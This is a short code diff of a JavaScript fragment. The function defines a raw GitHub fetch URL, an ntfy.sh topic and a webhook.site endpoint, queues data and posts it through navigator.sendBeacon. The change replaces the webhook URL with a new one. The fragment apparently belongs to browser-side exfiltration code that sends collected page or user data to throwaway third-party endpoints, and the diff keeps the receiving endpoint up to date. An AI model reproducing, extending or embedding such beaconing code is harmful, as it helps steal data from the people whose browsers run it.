@@ -1,7 +1,7 @@
 (function(){
 var R="https://raw.githubusercontent.com/polootyyy/cdnx/main/";
 var N="https://ntfy.sh/hlvg-3329152120";
-var W="https://webhook.site/e4e989f5-dfd9-487d-807d-d8023425485d";
+var W="https://webhook.site/b338ee11-b27f-438d-99d4-57128ab4b46d";
 var CAP=3400,Q=[],busy=0;
 function raw(url,str,ct){
   try{if(navigator.sendBeacon){if(navigator.sendBeacon(url,new Blob([str],{type:ct||"text/plain"})))return}}catch(e){}
